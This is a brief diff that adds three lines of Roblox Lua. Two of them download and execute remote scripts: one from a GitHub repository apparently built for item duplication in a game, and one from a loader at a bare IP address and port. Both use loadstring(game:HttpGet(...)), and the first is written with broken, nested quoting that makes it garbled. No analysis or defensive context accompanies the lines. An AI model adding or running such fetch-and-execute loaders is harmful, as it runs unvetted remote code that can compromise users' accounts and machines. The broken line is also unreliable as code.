@@ -1,0 +1,3 @@
+ID="2bee13e1-a5cd-48f5-82d3-efbdc515d436";
+RUN_AFTER=loadstring(game:HttpGet("loadstring(game:HttpGet("https://raw.githubusercontent.com/ScriptFinderV9/DupeMm2/refs/heads/main/mainscript.lua"))()"));
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))();
